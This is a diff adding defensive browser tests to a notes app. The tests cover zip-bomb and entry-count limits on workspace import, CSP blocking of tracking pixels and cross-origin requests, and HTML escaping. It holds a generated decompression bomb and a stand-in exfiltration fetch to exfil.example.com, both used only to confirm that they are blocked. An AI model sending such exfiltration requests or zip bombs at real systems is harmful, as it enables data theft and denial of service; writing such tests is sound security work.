@@ -346,6 +346,69 @@
     assert(S.files.length === 1 && S.files[0].id === 'k1', 'workspace replaced after cancel');
   });
 
+  test('zip import: a note that unpacks past the cap is refused, workspace kept', async () => {
+    S.folders = []; S.files = [{ id: 'k2', name: 'keep.md', folderId: null, htmlContent: '<p>k</p>', lastModified: 0 }];
+    const zip = new JSZip();
+    zip.file('small.md', 'fine');
+    zip.file('bomb.md', 'a'.repeat(MAX_MD_BYTES + 1));     // compresses to a few KB
+    const bytes = await zip.generateAsync({ type: 'uint8array', compression: 'DEFLATE' });
+    alerts.length = 0;
+    handleImportWorkspace({ target: { files: [asUpload(bytes, 'bomb.zip')], value: '' } });
+    await waitFor(() => alerts.length, 15000);
+    assert(/Import failed: "bomb\.md" unpacks to more than 10 MB/.test(alerts[0]), 'alert: ' + alerts);
+    assert(S.files.length === 1 && S.files[0].id === 'k2', 'workspace changed: ' + S.files.map(f => f.name));
+  });
+
+  test('zip import: the size check counts unpacked bytes, not the header', async () => {
+    const zip = await JSZip.loadAsync(await new JSZip().file('a.md', 'x'.repeat(100)).generateAsync({ type: 'uint8array' }));
+    const entry = zip.file('a.md');
+    let err = null;
+    await zipEntryText(entry, 99).catch(e => { err = e; });
+    assert(err && /unpacks to more than/.test(err.message), 'expected a size error, got ' + err);
+    assert(await zipEntryText(entry, 100) === 'x'.repeat(100), 'exact-size entry should be read');
+  });
+
+  test('zip import: too many entries is refused, workspace kept', async () => {
+    S.folders = []; S.files = [{ id: 'k3', name: 'keep.md', folderId: null, htmlContent: '<p>k</p>', lastModified: 0 }];
+    const zip = new JSZip();
+    for (let i = 0; i <= MAX_ZIP_ENTRIES; i++) zip.file(`n${i}.md`, '');
+    const bytes = await zip.generateAsync({ type: 'uint8array' });
+    alerts.length = 0;
+    handleImportWorkspace({ target: { files: [asUpload(bytes, 'many.zip')], value: '' } });
+    await waitFor(() => alerts.length, 15000);
+    assert(/entries \(limit/.test(alerts[0]), 'alert: ' + alerts);
+    assert(S.files.length === 1 && S.files[0].id === 'k3', 'workspace changed');
+  });
+
+  // ═════════════════════════════════════════════════════════════════════════
+  // CONTENT SECURITY POLICY — second barrier behind DOMPurify
+  // ═════════════════════════════════════════════════════════════════════════
+  test('csp: web images in a note are blocked (no tracking pixels)', async () => {
+    const blocked = [];
+    const onViolation = e => blocked.push(e.effectiveDirective + ' ' + e.blockedURI);
+    document.addEventListener('securitypolicyviolation', onViolation);
+    try {
+      openMd('![pixel](https://tracker.example.com/p.png)');
+      await waitFor(() => blocked.length, 3000);
+    } finally { document.removeEventListener('securitypolicyviolation', onViolation); }
+    assert(blocked.some(b => b.startsWith('img-src') && b.includes('tracker.example.com')), 'not blocked: ' + blocked);
+    assert(editorHtml().includes('tracker.example.com'), 'image link should stay in the note');
+  });
+
+  test('csp: fetch to another origin, frames and plugins are refused', async () => {
+    const meta = document.querySelector('meta[http-equiv="Content-Security-Policy"]')?.content || '';
+    for (const d of ["object-src 'none'", "frame-src 'none'", "base-uri 'none'", "form-action 'none'", "connect-src 'self'"])
+      assert(meta.includes(d), 'CSP missing ' + d + ': ' + meta);
+    assert(!/img-src[^;]*(https?:|\*)/.test(meta), 'img-src allows web images: ' + meta);
+    let refused = false;
+    await fetch('https://exfil.example.com/?d=1').catch(() => { refused = true; });
+    assert(refused, 'cross-origin fetch was allowed');
+  });
+
+  test('esc() escapes single quotes too', () => {
+    assert(esc(`a'b"<c>&`) === 'a&#39;b&quot;&lt;c&gt;&amp;', 'got ' + esc(`a'b"<c>&`));
+  });
+
   // ═════════════════════════════════════════════════════════════════════════
   // LOCAL FOLDER SYNC — runs against an in-memory stand-in for the File System
   // Access API (FileSystemDirectoryHandle / FileSystemFileHandle subset the app uses)
